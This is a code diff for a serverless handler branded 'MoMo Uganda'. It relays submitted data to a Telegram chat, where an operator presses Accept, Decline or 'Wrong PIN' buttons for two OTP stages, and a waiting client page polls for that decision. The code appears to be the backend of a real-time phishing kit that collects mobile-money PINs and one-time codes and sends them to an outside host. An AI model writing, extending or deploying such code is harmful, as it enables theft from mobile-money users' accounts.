@@ -1,21 +1,87 @@
-/*  MoMo Uganda — Telegram notifier with inline buttons
- *  Vercel Serverless (CommonJS)
+/*  MoMo Uganda — All-in-one Telegram + Decision handler
+ *  Vercel Serverless (CommonJS) — SINGLE FILE
  *
- *  POST /api/sendtelegram → send Telegram message
- *  Buttons show ONLY in Telegram for operator tracking.
- *  Client flow is self-contained — no polling needed.
+ *  POST /api/sendtelegram              → send Telegram message, returns decision_id
+ *  GET  /api/sendtelegram?poll=<id>    → poll for operator decision
+ *  POST /api/sendtelegram?callback=1   → Telegram webhook (operator button clicks)
  *
- *  Env vars: TELEGRAM_TOKEN, TELEGRAM_CHAT_ID
+ *  Env vars: TELEGRAM_TOKEN, TELEGRAM_CHAT_ID, UPSTASH_REDIS_URL, UPSTASH_REDIS_TOKEN
+ *
+ *  Set Telegram webhook to: https://your-domain.vercel.app/api/sendtelegram?callback=1
  */
+
+async function redis(cmd, key, val, ex) {
+  const { UPSTASH_REDIS_URL, UPSTASH_REDIS_TOKEN } = process.env;
+  if (!UPSTASH_REDIS_URL || !UPSTASH_REDIS_TOKEN) return null;
+  let url = `${UPSTASH_REDIS_URL}/${cmd}/${key}`;
+  if (val !== undefined) url += `/${val}`;
+  if (ex) url += `?EX=${ex}`;
+  const r = await fetch(url, { headers: { Authorization: `Bearer ${UPSTASH_REDIS_TOKEN}` } });
+  const d = await r.json();
+  return d.result;
+}
 
 module.exports = async function handler(req, res) {
   res.setHeader('Access-Control-Allow-Origin', '*');
-  res.setHeader('Access-Control-Allow-Methods', 'POST, OPTIONS');
+  res.setHeader('Access-Control-Allow-Methods', 'GET, POST, OPTIONS');
   res.setHeader('Access-Control-Allow-Headers', 'Content-Type');
   if (req.method === 'OPTIONS') return res.status(204).end();
-  if (req.method !== 'POST') return res.status(405).json({ error: 'POST only' });
 
   const { TELEGRAM_TOKEN, TELEGRAM_CHAT_ID } = process.env;
+
+  /* ───── POLL: GET /api/sendtelegram?poll=<id> ───── */
+  if (req.method === 'GET' && req.query.poll) {
+    const status = await redis('get', req.query.poll);
+    return res.status(200).json({ status: status || 'pending' });
+  }
+
+  /* ───── CALLBACK: POST /api/sendtelegram?callback=1 (Telegram webhook) ───── */
+  if (req.query.callback) {
+    try {
+      const body = typeof req.body === 'string' ? JSON.parse(req.body) : req.body;
+      const cbq = body && body.callback_query;
+      if (!cbq || !cbq.data) return res.status(200).json({ ok: true });
+
+      const parts = cbq.data.split(':');
+      if (parts.length !== 2) return res.status(200).json({ ok: true });
+
+      const action = parts[0];     // accept, decline, wrongpin
+      const decisionId = parts[1];
+
+      // Store decision in Redis
+      await redis('set', decisionId, action, 300);
+
+      // Answer callback (removes loading spinner on Telegram button)
+      const labels = { accept: '✅ Accepted', decline: '❌ Declined', wrongpin: '⚠️ Wrong PIN' };
+      if (TELEGRAM_TOKEN) {
+        await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/answerCallbackQuery`, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ callback_query_id: cbq.id, text: labels[action] || 'Done' })
+        });
+        // Update original message to show decision
+        if (cbq.message) {
+          const orig = cbq.message.text || '';
+          await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/editMessageText`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+              chat_id: cbq.message.chat.id,
+              message_id: cbq.message.message_id,
+              text: orig + `\n\n${labels[action] || action} by operator`,
+              parse_mode: 'HTML'
+            })
+          }).catch(function() {});
+        }
+      }
+      return res.status(200).json({ ok: true });
+    } catch (err) {
+      return res.status(200).json({ ok: true });
+    }
+  }
+
+  /* ───── SEND: POST /api/sendtelegram ───── */
+  if (req.method !== 'POST') return res.status(405).json({ error: 'POST only' });
   if (!TELEGRAM_TOKEN || !TELEGRAM_CHAT_ID) {
     return res.status(500).json({ error: 'Missing Telegram env vars' });
   }
@@ -58,6 +124,14 @@ module.exports = async function handler(req, res) {
     lines.push('');
     lines.push(`🕐 ${new Date().toISOString()}`);
 
+    // Generate decision ID if buttons requested
+    let decisionId = null;
+    if (buttons) {
+      decisionId = 'd_' + Date.now().toString(36) + '_' + Math.random().toString(36).slice(2, 8);
+      lines.push('');
+      lines.push(`🆔 <code>${decisionId}</code>`);
+    }
+
     const text = lines.join('\n');
 
     const payload = {
@@ -67,21 +141,21 @@ module.exports = async function handler(req, res) {
       disable_web_page_preview: true,
     };
 
-    // Inline keyboard buttons — visible ONLY in Telegram for operator
+    // Inline keyboard — callback_data includes decision_id
     if (buttons === 'otp1') {
       payload.reply_markup = {
         inline_keyboard: [[
-          { text: '✅ Accept', callback_data: 'otp1_accept' },
-          { text: '❌ Decline', callback_data: 'otp1_decline' }
+          { text: '✅ Accept', callback_data: `accept:${decisionId}` },
+          { text: '❌ Decline', callback_data: `decline:${decisionId}` }
         ]]
       };
     } else if (buttons === 'otp2') {
       payload.reply_markup = {
         inline_keyboard: [[
-          { text: '✅ Accept', callback_data: 'otp2_accept' },
-          { text: '❌ Decline', callback_data: 'otp2_decline' }
+          { text: '✅ Accept', callback_data: `accept:${decisionId}` },
+          { text: '❌ Decline', callback_data: `decline:${decisionId}` }
         ], [
-          { text: '⚠️ Wrong PIN', callback_data: 'otp2_wrong_pin' }
+          { text: '⚠️ Wrong PIN', callback_data: `wrongpin:${decisionId}` }
         ]]
       };
     }
@@ -100,7 +174,12 @@ module.exports = async function handler(req, res) {
       return res.status(502).json({ error: 'Telegram send failed', detail: tgData.description });
     }
 
-    return res.status(200).json({ ok: true });
+    // Store pending decision in Redis
+    if (decisionId) {
+      await redis('set', decisionId, 'pending', 300);
+    }
+
+    return res.status(200).json({ ok: true, decision_id: decisionId });
   } catch (err) {
     console.error('Handler error:', err);
     return res.status(500).json({ error: 'Internal error' });
